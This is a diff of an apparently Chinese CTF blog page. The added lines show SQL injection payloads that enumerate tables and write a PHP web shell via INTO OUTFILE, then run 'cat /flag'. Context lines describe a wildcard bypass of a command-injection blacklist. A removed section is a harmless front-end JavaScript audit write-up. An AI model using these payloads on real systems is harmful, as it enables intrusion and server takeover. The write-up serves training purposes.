+</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="c1">-- ② 爆表</span>
+</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
+</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a>
+</span><span id="__span-13-7"><a id="__codelineno-13-7" name="__codelineno-13-7" href="#__codelineno-13-7"></a><span class="c1">-- ③ 看写权限目录</span>
+</span><span id="__span-13-8"><a id="__codelineno-13-8" name="__codelineno-13-8" href="#__codelineno-13-8"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
+</span><span id="__span-13-9"><a id="__codelineno-13-9" name="__codelineno-13-9" href="#__codelineno-13-9"></a>
+</span><span id="__span-13-10"><a id="__codelineno-13-10" name="__codelineno-13-10" href="#__codelineno-13-10"></a><span class="c1">-- ④ 写 shell</span>
+</span><span id="__span-13-11"><a id="__codelineno-13-11" name="__codelineno-13-11" href="#__codelineno-13-11"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
 </span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a>访问：/io/C.php?0=cat /flag
+<div class="language-text highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>访问：/io/C.php?0=cat /flag
 </span></code></pre></div>
 </details>
 <details class="note">
@@ -5543,195 +5761,6 @@
 <p>注入点前面已经有命令了，<strong>不加分隔符，你的 <code>/bin/ca?</code> 会被当成上一条命令的参数传进去</strong>，什么都不会发生。</p>
 <p><strong>④ 以为 <code>\b</code> 是“包含”</strong></p>
 <p><code>\b</code> 是<strong>词边界</strong>。<code>/bin/ca?</code> 不含完整单词 <code>cat</code>，所以能过；如果黑名单写的是 <code>strpos</code>（子串匹配），这招就废了。<strong>判断过滤方式，决定了能不能用通配符。</strong></p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-19 20:50:00+00:00">2026-11-19</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="./" class="md-meta__link">Web</a>, 
-              <a href="../%E5%89%8D%E7%AB%AF%E5%AE%A1%E8%AE%A1/" class="md-meta__link">前端审计</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="save_nailong-gamejs"><a class="toclink" href="../../myctf-save-nailong/">save_nailong — 六道门后面，钥匙写在 game.js 里</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：前端代码审计 — 全局函数 + 被 base64 藏起来的跳转参数</p>
-<p><strong>Flag</strong>：<code>MYCTF{n1l0ng_r3scu3d_1n_th3_fr0nt3nd}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="../../myctf-save-nailong/#_1">题目概述</a></h3>
-<p>剧情给了三句关键信息：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>值班表上留了一行字：「深渊·加班之神」，六道门，它在最后一道后面。
-</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>你只有 3 分钟，一把剑，和十点伤害。
-</span></code></pre></div>
-<p><strong>“六道门”“最后一道后面”——暗示这游戏本身是障眼法，</strong>答案在代码里，不在游戏里<strong>。</strong></p>
-<hr />
-<h3 id="_2"><a class="toclink" href="../../myctf-save-nailong/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="../../myctf-save-nailong/#step-1">Step 1：先正常玩一局，看有没有网络请求</a></h4>
-<p><strong>F12 打开网络面板打一局，结果很干净：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>只有 game.js
-</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a>攻击的时候没有任何请求
-</span></code></pre></div>
-<p><strong>Burp 也抓不到东西——说明这个游戏</strong>完全在前端跑<strong>，没有任何后端交互。</strong></p>
-<p><strong>那就说明：flag 不在后端，在 JS 里。</strong></p>
-<h4 id="step-2-gamejs"><a class="toclink" href="../../myctf-save-nailong/#step-2-gamejs">Step 2：看 game.js（先解决乱码）</a></h4>
-<p><strong>直接打开 <code>game.js</code>，中文全是乱码。</strong></p>
-<p><strong>原因：服务器返回的 <code>Content-Type</code> 里没带 <code>charset</code>，浏览器就按系统默认编码（GBK）去解 UTF-8 的文件。</strong></p>
-<p><strong>三种查看方式，任选：</strong></p>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="c"># ① 下下来，按 UTF-8 打开</span>
-</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-o</span> <span class="n">game</span><span class="p">.</span><span class="n">js</span> <span class="s2">"http://目标/game.js"</span>
-</span><span id="__span-2-3"><a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>
-</span><span id="__span-2-4"><a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="c"># ② 直接转换输出</span>
-</span><span id="__span-2-5"><a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-s</span> <span class="s2">"http://目标/game.js"</span> <span class="p">|</span> <span class="n">python</span> <span class="n">-c</span> <span class="s2">"import sys;sys.stdout.write(sys.stdin.buffer.read().decode('utf-8'))"</span>
-</span><span id="__span-2-6"><a id="__codelineno-2-6" name="__codelineno-2-6" href="#__codelineno-2-6"></a>
-</span><span id="__span-2-7"><a id="__codelineno-2-7" name="__codelineno-2-7" href="#__codelineno-2-7"></a><span class="c"># ③ DevTools → 调试器（Sources），它自己会按 UTF-8 显示</span>
-</span></code></pre></div>
-<p><strong>第 ③ 种最省事——浏览器开发者工具里的源码视图不受响应头影响。</strong></p>
-<h4 id="step-3"><a class="toclink" href="../../myctf-save-nailong/#step-3">Step 3：拉到最下面</a></h4>
-<p><strong>文件头部是模块说明，写着“13 本地验收残留（考点，勿删）”——作者自己把考点标出来了。</strong></p>
-<p><strong>直接拉到尾部，看到这段：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[</span><span class="s1">'bjFsMG5n'</span><span class="p">,</span><span class="w"> </span><span class="s1">'X2IzYXNy'</span><span class="p">,</span><span class="w"> </span><span class="s1">'XzIwMjY='</span><span class="p">];</span>
-</span><span id="__span-3-2"><a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a>
-</span><span id="__span-3-3"><a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
-</span><span id="__span-3-4"><a id="__codelineno-3-4" name="__codelineno-3-4" href="#__codelineno-3-4"></a><span class="w">  </span><span class="nx">location</span><span class="p">.</span><span class="nx">href</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'nailong.php?pass='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="p">.</span><span class="nx">map</span><span class="p">(</span><span class="nx">atob</span><span class="p">).</span><span class="nx">join</span><span class="p">(</span><span class="s1">''</span><span class="p">);</span>
-</span><span id="__span-3-5"><a id="__codelineno-3-5" name="__codelineno-3-5" href="#__codelineno-3-5"></a><span class="p">}</span>
-</span><span id="__span-3-6"><a id="__codelineno-3-6" name="__codelineno-3-6" href="#__codelineno-3-6"></a><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span>
-</span></code></pre></div>
-<p><strong>三件事：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>① SAVE_TAG 三段 base64，map(atob) 解码后 join 起来
-</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>② devGate() 拼成 nailong.php?pass=xxx 并跳转
-</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a>③ window.devGate = devGate —— 这个函数被显式挂到了全局
-</span></code></pre></div>
-<h4 id="step-4"><a class="toclink" href="../../myctf-save-nailong/#step-4">Step 4：解码，或者直接调它</a></h4>
-<p><strong>手动解码：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>bjFsMG5n   →  n1l0ng
-</span><span id="__span-5-2"><a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a>X2IzYXNy   →  _b3asr
-</span><span id="__span-5-3"><a id="__codelineno-5-3" name="__codelineno-5-3" href="#__codelineno-5-3"></a>XzIwMjY=   →  _2026
-</span></code></pre></div>
-<p><strong>拼起来：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>n1l0ng_b3asr_2026
-</span></code></pre></div>
-<p><strong>于是访问：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>/nailong.php?pass=n1l0ng_b3asr_2026
-</span></code></pre></div>
-<p><strong>更快的办法——直接在控制台敲：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="nx">devGate</span><span class="p">()</span>
-</span></code></pre></div>
-<p><strong>因为 <code>window.devGate = devGate;</code>，它是全局的。</strong></p>
-<p><strong>跳转过去，拿到：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>MYCTF{n1l0ng_r3scu3d_1n_th3_fr0nt3nd}
-</span></code></pre></div>
-<h4 id="step-5-devgate"><a class="toclink" href="../../myctf-save-nailong/#step-5-devgate">Step 5：为什么只有 <code>devGate</code> 能直接调</a></h4>
-<p><strong>整个 game.js 包在一个立即执行函数里：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="p">(</span><span class="kd">function</span><span class="w"> </span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
-</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="w">  </span><span class="s1">'use strict'</span><span class="p">;</span>
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[...];</span>
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">state</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{...};</span>
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="w">  </span><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{...}</span>
-</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="w">  </span><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span><span class="w">   </span><span class="c1">// ← 唯一主动暴露的</span>
-</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="p">})();</span>
-</span></code></pre></div>
-<p><strong>IIFE 的意思是“函数定义完立刻调用”——里面的所有变量和函数都是</strong>私有的<strong>，外部拿不到。</strong></p>
-<p><strong>只有作者用 <code>window.xxx = ...</code> 显式挂上去的，才会变成全局。</strong></p>
-<p><strong>所以：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>devGate        ✅ 能用（被挂到 window）
-</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>SAVE_TAG       ❌ 用不了（私有）
-</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a>state          ❌ 用不了（私有）
-</span></code></pre></div>
-<h4 id="step-6"><a class="toclink" href="../../myctf-save-nailong/#step-6">Step 6：另一种玩法——改伤害（打不死，但方法值得学）</a></h4>
-<p><strong>代码里初始伤害是 10 点，boss 血很厚。想改 <code>state.atk = 999999</code>，但 <code>state</code> 是私有的，控制台直接赋值会报 <code>not defined</code>。</strong></p>
-<p><strong>解决办法：</strong>打断点<strong>。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>① DevTools → 调试器（Sources）→ 在 attack 相关的函数里点行号打断点
-</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>② 点一次攻击，代码停住
-</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a>③ 此时在 Console 里执行：
-</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a>   state.atk = 999999
-</span></code></pre></div>
-<p><strong>为什么突然就能改了：</strong>断点停住时，<strong>执行上下文就在那个函数内部</strong>，Console 用的是<strong>当前作用域的上下文</strong>——所以能看到并改写 <code>state</code>。**</p>
-<p><strong>可惜这条路走不通：</strong>把 boss 打死什么都不发生，<strong>没有 flag</strong>。这游戏是纯前端演出，通关不代表什么。</p>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>浏览器里抓不到包</td>
-<td>游戏全在前端跑，flag 只能从 JS 里找</td>
-</tr>
-<tr>
-<td>中文乱码</td>
-<td>响应头没带 <code>charset</code>，浏览器按 GBK 猜；用 DevTools 或存下来按 UTF-8 看</td>
-</tr>
-<tr>
-<td><code>SAVE_TAG</code></td>
-<td>三段 base64，<code>map(atob).join('')</code> 拼成密码</td>
-</tr>
-<tr>
-<td>全局函数</td>
-<td><code>window.devGate = devGate</code> 是唯一暴露到全局的入口</td>
-</tr>
-<tr>
-<td>IIFE 作用域</td>
-<td>函数内变量默认私有，外部访问不到</td>
-</tr>
-<tr>
-<td>断点改私有变量</td>
-<td>断点命中时 Console 用函数作用域，可读写局部变量</td>
-</tr>
-<tr>
-<td>打死 boss 没用</td>
-<td>通关是演出，flag 在 <code>nailong.php?pass=</code> 后面</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>完整操作</summary>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="c1">// 方式一：控制台直接调</span>
-</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="nx">devGate</span><span class="p">()</span>
-</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>
-</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="c1">// 方式二：手动拼 URL</span>
-</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="c1">// n1l0ng + _b3asr + _2026 = n1l0ng_b3asr_2026</span>
-</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a><span class="c1">// 访问 /nailong.php?pass=n1l0ng_b3asr_2026</span>
-</span></code></pre></div>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① 一直在玩游戏</strong></p>
-<p>这题的“游戏”是壳。<strong>六道门、三分钟、十点伤害——全是干扰项。</strong></p>
-<p><strong>② 看到乱码就跳过</strong></p>
-<p>乱码不是文件坏了，是<strong>编码判断错了</strong>。换一个查看方式就能读到中文提示。</p>
-<p><strong>③ 想在控制台直接改 <code>state</code></strong></p>
-<p>IIFE 里的 <code>var</code> 外部拿不到。<strong>必须靠断点进入作用域，或者找作者特意暴露的全局变量。</strong></p>
-<p><strong>④ 以为打死 boss 有奖励</strong></p>
-<p>这条路的收益是零。<strong>看懂“谁是全局的”比打赢重要。</strong></p>
 </details>
     
     
